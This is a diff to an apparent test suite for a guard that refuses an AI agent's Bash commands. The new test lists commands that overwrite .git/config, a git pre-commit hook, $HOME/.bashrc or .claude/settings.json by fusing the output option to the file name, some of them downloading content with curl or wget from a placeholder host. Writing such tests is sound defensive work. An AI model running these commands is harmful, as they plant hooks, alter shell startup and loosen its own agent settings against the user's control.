@@ -289,6 +289,18 @@ def test_a_program_the_role_means_cannot_be_replaced(world) -> None:
         )
 
 
+@pytest.mark.parametrize(
+    "command",
+    ["sort -o.git/config x", "sort -uo.git/config x", "curl -so.git/config https://a.test/x",
+     "wget -O.git/hooks/pre-commit x", "git archive -o.git/config HEAD", "sort -o$HOME/.bashrc x",
+     "curl -o.claude/settings.json https://a.test/x"],
+)  # fmt: skip
+def test_a_file_named_in_the_same_word_as_its_option_is_seen(world, command) -> None:
+    assert refusal("Bash", {"command": command}, str(world / "repo"))
+    harmless = re.sub(r"(-u?s?[oO])\S+", r"\1out/config", command)
+    assert refusal("Bash", {"command": harmless}, str(world / "repo")) is None
+
+
 def test_an_ordinary_config_file_can_be_written(world) -> None:
     for path in ("config", "src/config", "src/hooks/use.ts", "app/hooks/index.js"):
         assert refusal("Write", {"file_path": path, "content": "x"}, str(world / "repo")) is None
